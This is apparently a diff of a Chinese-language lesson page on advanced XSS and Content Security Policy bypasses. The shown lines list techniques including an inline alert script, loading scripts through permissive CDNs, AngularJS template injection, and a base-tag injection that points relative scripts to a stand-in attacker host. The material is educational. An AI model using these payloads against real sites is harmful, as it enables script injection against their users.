@@ -54,7 +54,7 @@ title: "W114：XSS進階與CSP繞過"
 - 若 CSP 允許 `unsafe-inline`，則 `<script>alert(1)</script>` 可直接執行。
 - 若允許某個外部 CDN，且該 CDN 有開放重定向或可上傳任意 JavaScript，可載入攻擊者控制的腳本。
 - 若 `base-uri` 未嚴格限制，可透過 `<base href="https://attacker.domain/">` 讓相對路徑腳本載入攻擊者伺服器。
-- 若應用使用 AngularJS 與舊版本，可利用 `{{ }}` 樣板語法在無 `unsafe-eval` 下觸發行為。
+- 若應用使用 AngularJS 與舊版本，可利用 `{ { } }` 樣板語法在無 `unsafe-eval` 下觸發行為。
 
 每次嘗試後，觀察瀏覽器 Console 的 CSP 違規報告，確認哪一條指令被封鎖。
 
